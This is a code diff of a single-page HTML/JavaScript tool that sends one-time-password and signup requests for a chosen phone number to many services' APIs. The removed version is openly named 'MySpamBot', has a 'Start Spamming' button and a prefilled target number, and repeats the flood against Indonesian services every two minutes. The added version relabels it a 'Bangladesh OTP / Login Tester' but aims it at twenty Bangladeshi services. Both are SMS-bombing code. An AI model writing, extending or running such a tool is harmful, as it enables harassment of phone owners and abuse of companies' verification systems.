@@ -1,253 +1,190 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>MySpamBot Web Interface</title>
-    <style>
-        :root {
-            --bg-color: #121212;
-            --card-bg: #1e1e1e;
-            --text-main: #e0e0e0;
-            --accent-green: #00ff41;
-            --accent-red: #ff3b3b;
-            --accent-blue: #00bcd4;
-        }
-
-        body {
-            font-family: 'Courier New', Courier, monospace;
-            background-color: var(--bg-color);
-            color: var(--text-main);
-            margin: 0;
-            padding: 20px;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            min-height: 100vh;
-        }
-
-        .container {
-            background-color: var(--card-bg);
-            width: 100%;
-            max-width: 600px;
-            padding: 30px;
-            border-radius: 15px;
-            box-shadow: 0 0 20px rgba(0, 255, 65, 0.2);
-            border: 1px solid #333;
-        }
-
-        h1 {
-            text-align: center;
-            color: var(--accent-green);
-            margin-bottom: 30px;
-            text-transform: uppercase;
-            letter-spacing: 2px;
-        }
-
-        .input-group {
-            margin-bottom: 20px;
-        }
-
-        label {
-            display: block;
-            margin-bottom: 8px;
-            color: var(--accent-blue);
-        }
-
-        input[type="text"] {
-            width: 100%;
-            padding: 12px;
-            background-color: #2c2c2c;
-            border: 1px solid #444;
-            color: white;
-            font-family: inherit;
-            box-sizing: border-box;
-            border-radius: 5px;
-        }
-
-        button {
-            width: 100%;
-            padding: 15px;
-            background-color: var(--accent-green);
-            color: black;
-            font-weight: bold;
-            border: none;
-            border-radius: 5px;
-            cursor: pointer;
-            transition: all 0.3s ease;
-            text-transform: uppercase;
-        }
-
-        button:hover {
-            background-color: #00cc33;
-            box-shadow: 0 0 15px var(--accent-green);
-        }
-
-        button.stop-btn {
-            background-color: var(--accent-red);
-            color: white;
-            display: none; /* Hidden by default */
-        }
-
-        .status-panel {
-            margin-top: 20px;
-            height: 300px;
-            background-color: #000;
-            border: 1px solid #444;
-            padding: 10px;
-            overflow-y: auto;
-            font-size: 14px;
-        }
-
-        .log-entry {
-            margin-bottom: 5px;
-            border-bottom: 1px solid #222;
-            padding-bottom: 2px;
-        }
-
-        .log-time { color: var(--accent-blue); font-size: 0.8em; }
-        .log-api { color: var(--accent-green); font-weight: bold; }
-        .log-status { color: #aaa; }
-        .error { color: var(--accent-red); }
-
-        /* Scrollbar styling */
-        .status-panel::-webkit-scrollbar { width: 8px; }
-        .status-panel::-webkit-scrollbar-thumb { background: #444; border-radius: 4px; }
-    </style>
+<meta charset="UTF-8">
+<title>Bangladesh OTP / Login Tester</title>
+<style>
+    :root{
+        --bg:#1e1e1e;
+        --card:#2d2d2d;
+        --text:#e0e0e0;
+        --green:#00ff41;
+        --red:#ff3b3b;
+        --blue:#00bcd4;
+        --font:"Courier New",Courier,monospace;
+    }
+    body{margin:0;font-family:var(--font);background:var(--bg);color:var(--text);}
+    .container{max-width:700px;margin:auto;padding:20px;}
+    h1{color:var(--green);text-align:center;letter-spacing:1.5px;}
+    .group{margin:15px 0;}
+    label{display:block;color:var(--blue);margin-bottom:5px;}
+    input[type=text], select{
+        width:100%;padding:10px;border:none;border-radius:4px;background:var(--card);color:var(--text);
+    }
+    button{width:100%;padding:12px;border:none;border-radius:4px;margin-top:10px;background:var(--green);color:black;font-weight:bold;cursor:pointer;}
+    button.stop{background:var(--red);display:none;}
+    #log{background:var(--card);padding:10px;height:300px;overflow-y:auto;font-size:.9em;margin-top:20px;border-radius:4px;}
+    .entry{margin-bottom:8px;}
+    .time{color:var(--blue);font-weight:bold;}
+    .service{color:var(--green);}
+    .error{color:var(--red);}
+</style>
 </head>
 <body>
-
 <div class="container">
-    <h1>MySpamBot Web</h1>
-    
-    <div class="input-group">
-        <label for="targetNumber">Target Number (e.g., 0895...):</label>
-        <input type="text" id="targetNumber" placeholder="08xxxxxxxxxx" value="089508226367">
+    <h1>Bangladesh OTP / Login Tester</h1>
+    <div class="group">
+        <label for="phone">Phone Number (with or without +880)</label>
+        <input type="text" id="phone" placeholder="8801234567890">
     </div>
-
-    <button id="startBtn" onclick="startSpam()">Start Spamming</button>
-    <button id="stopBtn" class="stop-btn" onclick="stopSpam()">Stop</button>
-
-    <div class="status-panel" id="consoleOutput">
-        <div class="log-entry"><span class="log-time">System:</span> Ready to start...</div>
+    <div class="group">
+        <label for="service">Service (or All)</label>
+        <select id="service">
+            <option value="all">All</option>
+            <option value="Chorki">Chorki</option>
+            <option value="DocTime">DocTime</option>
+            <option value="RedX">RedX</option>
+            <option value="Shikho">Shikho</option>
+            <option value="KFC BD">KFC BD</option>
+            <option value="OsudPotro">OsudPotro</option>
+            <option value="Arogga">Arogga</option>
+            <option value="Kabbik">Kabbik</option>
+            <option value="Medeasy">Medeasy</option>
+            <option value="Pathao">Pathao</option>
+            <option value="10 Minute School">10 Minute School</option>
+            <option value="Ostad">Ostad</option>
+            <option value="Binge">Binge</option>
+            <option value="Toffee">Toffee</option>
+            <option value="Chaldal">Chaldal</option>
+            <option value="Shohoz">Shohoz</option>
+            <option value="Jatri">Jatri</option>
+            <option value="SteadFast">SteadFast</option>
+            <option value="Pickaboo">Pickaboo</option>
+            <option value="Paperfly">Paperfly</option>
+        </select>
     </div>
+    <button id="startBtn">Start</button>
+    <button id="stopBtn" class="stop">Stop</button>
+    <div id="log"></div>
 </div>
 
 <script>
-    let isRunning = false;
-    let logs = document.getElementById('consoleOutput');
-    
-    // Helper: Add log to screen
-    function addLog(message, type = 'info') {
-        const time = new Date().toLocaleTimeString();
-        const div = document.createElement('div');
-        div.className = 'log-entry';
-        
-        let content = `<span class="log-time">[${time}]</span> `;
-        if (type === 'api') {
-            content += `<span class="log-api">${message}</span>`;
-        } else if (type === 'error') {
-            content += `<span class="log-status" style="color:var(--accent-red)">${message}</span>`;
-        } else {
-            content += message;
-        }
-        
-        div.innerHTML = content;
-        logs.appendChild(div);
-        logs.scrollTop = logs.scrollHeight; // Auto scroll to bottom
+const API_CONFIG = [
+    {name:"Chorki", url:"https://api-dynamic.chorki.com/v1/auth/login", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"phone":"{number}"}},
+    {name:"DocTime", url:"https://api.doctime.com.bd/api/authenticate", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"RedX", url:"https://api.redx.com.bd/v1/user/signup", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"phone":"{number}"}},
+    {name:"Shikho", url:"https://api.shikho.com/auth/v2/send/sms", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"KFC BD", url:"https://api.kfcbd.com/register", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"phone":"{number}"}},
+    {name:"OsudPotro", url:"https://api.osudpotro.com/api/v1/users/send_otp", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"phone_number":"{number}"}},
+    {name:"Arogga", url:"https://api.arogga.com/auth/v1/sms/send", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile":"{number}"}},
+    {name:"Kabbik", url:"https://api.kabbik.com/v1/auth/otpnew", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"phone_no":"{number}"}},
+    {name:"Medeasy", url:"https://api.medeasy.health/api/send-otp", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"Pathao", url:"https://api.pathao.com/v1/auth/otp/send", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"10 Minute School", url:"https://api.10minuteschool.com/v1/auth/send-otp", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"Ostad", url:"https://api.ostad.app/api/v1/auth/send-otp", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"Binge", url:"https://binge.buzz/api/v1/auth/send-otp", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"Toffee", url:"https://toffeelive.com/api/v1/login-otp", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"Chaldal", url:"https://chaldal.com/api/customer/login", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile":"{number}"}},
+    {name:"Shohoz", url:"https://api.shohoz.com/v1/auth/send-otp", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"Jatri", url:"https://api.jatri.co/api/v1/user/login", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"SteadFast", url:"https://steadfast.com.bd/api/v1/login", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"Pickaboo", url:"https://api.pickaboo.com/v1/auth/login", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}},
+    {name:"Paperfly", url:"https://api.paperfly.com.bd/v1/auth", method:"POST", headers:{'Content-Type':'application/json'}, payload:{"mobile_no":"{number}"}}
+];
+
+const logEl = document.getElementById('log');
+const startBtn = document.getElementById('startBtn');
+const stopBtn = document.getElementById('stopBtn');
+let running = false;
+
+// Utility: Append a log entry
+function addLog(text, type='info'){
+    const div = document.createElement('div');
+    div.className='entry';
+    const time = new Date().toLocaleTimeString();
+    if(type==='error'){
+        div.innerHTML = `<span class="time">[${time}]</span> <span class="error">${text}</span>`;
+    }else if(type==='service'){
+        div.innerHTML = `<span class="time">[${time}]</span> <span class="service">${text}</span>`;
+    }else{
+        div.innerHTML = `<span class="time">[${time}]</span> ${text}`;
     }
+    logEl.appendChild(div);
+    logEl.scrollTop = logEl.scrollHeight;
+}
 
-    // Helper: Fetch with timeout
-    async function fetchWithTimeout(resource, options = {}) {
-        const { timeout = 8000 } = options;
-        const controller = new AbortController();
-        const id = setTimeout(() => controller.abort(), timeout);
-        
-        try {
-            const response = await fetch(resource, {
-                ...options,
-                signal: controller.signal
-            });
-            clearTimeout(id);
-            return response;
-        } catch (error) {
-            clearTimeout(id);
-            throw error;
-        }
+// Wrapper for fetch with timeout (CORS may block many calls)
+async function fetchWithTimeout(url, init, timeout=12000){
+    const controller = new AbortController();
+    const id = setTimeout(()=>controller.abort(), timeout);
+    try{
+        const resp = await fetch(url, {...init, signal: controller.signal});
+        clearTimeout(id);
+        return resp;
+    }catch(e){
+        clearTimeout(id);
+        throw e;
     }
+}
 
-    // The Core Logic (Mapping Python Requests to JS Fetch)
-    async function runSpamCycle(nomor) {
-        const apis = [
-            { name: "Tokopedia", url: `https://accounts.tokopedia.com/otp/c/ajax/request-wa`, method: 'POST', headers: {'Content-Type': 'application/x-www-form-urlencoded'} },
-            { name: "Shopee", url: "https://shopee.co.id/api/v4/otp/send_vcode", method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({phone:"62"+nomor, force_channel:"true"}) },
-            { name: "Gojek", url: "https://api.gojekapi.com/v5/customers", method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({email: "test@test.com", name: "User", phone: "62"+nomor, signed_up_country: "ID"}) },
-            { name: "Tokopedia (V2)", url: `https://core.ktbs.io/v2/user/registration/otp/${nomor}`, method: 'GET' },
-            { name: "Payfazz", url: "https://api.payfazz.com/v2/phoneVerifications", method: 'POST', headers: {'Content-Type': 'application/x-www-form-urlencoded'}, body: `phone=0${nomor}` },
-            { name: "BukuWarung", url: "https://api-v2.bukuwarung.com/api/v2/auth/otp/send", method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({action:"LOGIN_OTP", countryCode:"+62", phone:nomor}) },
-            { name: "Alodokter", url: "https://www.alodokter.com/login-with-phone-number", method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({user: {phone: "0"+nomor}}) },
-            { name: "Dana (Mock)", url: `https://api.danacita.co.id/users/send_otp/?mobile_phone=${nomor}`, method: 'GET' },
-        ];
-
-        // Run multiple APIs in parallel or sequence
-        for (let api of apis) {
-            if (!isRunning) return;
-
-            addLog(`Sending to ${api.name}...`, 'api');
-            
-            try {
-                const response = await fetchWithTimeout(api.url, {
-                    method: api.method,
-                    headers: api.headers,
-                    body: api.body || undefined,
-                    mode: 'cors' // Browsers block some APIs without CORS
-                });
-
-                if (response.ok) {
-                    addLog(`${api.name}: Success (200 OK)`, 'info');
-                } else {
-                    addLog(`${api.name}: Error ${response.status}`, 'error');
-                }
-            } catch (err) {
-                // Note: Many APIs block browser requests due to CORS. 
-                // This is expected behavior for web-based tools without a proxy.
-                addLog(`${api.name}: Connection/Timeout`, 'info');
-            }
-
-            // Small delay between API calls
-            await new Promise(r => setTimeout(r, 500));
+// Execute one API
+async function runOne(api, number){
+    const payload = JSON.parse(JSON.stringify(api.payload).replace("{number}", number));
+    const init = {
+        method: api.method,
+        headers: api.headers,
+        body: JSON.stringify(payload)
+    };
+    try{
+        const resp = await fetchWithTimeout(api.url, init);
+        addLog(`${api.name}: ${resp.status} ${resp.statusText}`);
+        const txt = await resp.text();
+        try{
+            const json = JSON.parse(txt);
+            addLog(JSON.stringify(json, null, 2));
+        }catch{
+            addLog(txt.slice(0,200));
         }
-        
-        if(isRunning) {
-            addLog("Cycle Finished. Waiting...", 'info');
-            setTimeout(() => runSpamCycle(nomor), 120000); // Wait 120s like python script
-        }
+    }catch(e){
+        addLog(`${api.name} – ${e.message}`, 'error');
     }
+}
 
-    async function startSpam() {
-        const input = document.getElementById('targetNumber').value;
-        if(!input) {
-            alert("Please enter a number");
-            return;
-        }
-
-        isRunning = true;
-        document.getElementById('startBtn').style.display = 'none';
-        document.getElementById('stopBtn').style.display = 'block';
-        
-        addLog(`Infinite Loop Spam to ${input} is Ready!`, 'api');
-        
-        // Start the loop
-        runSpamCycle(input);
+// Main loop
+async function runAll(number, only){
+    for(const api of API_CONFIG){
+        if(only && api.name.toLowerCase()!==only.toLowerCase()) continue;
+        await runOne(api, number);
+        // small pause to avoid hammering
+        await new Promise(r=>setTimeout(r, 1000));
+        if(!running) break;  // Stop requested
     }
+}
 
-    function stopSpam() {
-        isRunning = false;
-        document.getElementById('startBtn').style.display = 'block';
-        document.getElementById('stopBtn').style.display = 'none';
-        addLog("Process stopped by user.", 'error');
+// Event handlers
+startBtn.addEventListener('click', async ()=>{
+    const number = document.getElementById('phone').value.trim();
+    if(!number){alert('Please enter a phone number');return;}
+    const service = document.getElementById('service').value;
+    running = true;
+    startBtn.style.display='none';
+    stopBtn.style.display='block';
+    addLog(`=== Starting ${service === 'all' ? 'ALL' : service} for ${number} ===`, 'service');
+    await runAll(number, service==='all'?null:service);
+    if(running){
+        addLog('=== Finished ===', 'service');
     }
+    running = false;
+    startBtn.style.display='block';
+    stopBtn.style.display='none';
+});
+
+stopBtn.addEventListener('click', ()=>{
+    running = false;
+    addLog('=== STOP REQUESTED ===', 'error');
+    startBtn.style.display='block';
+    stopBtn.style.display='none';
+});
 </script>
-
 </body>
 </html>
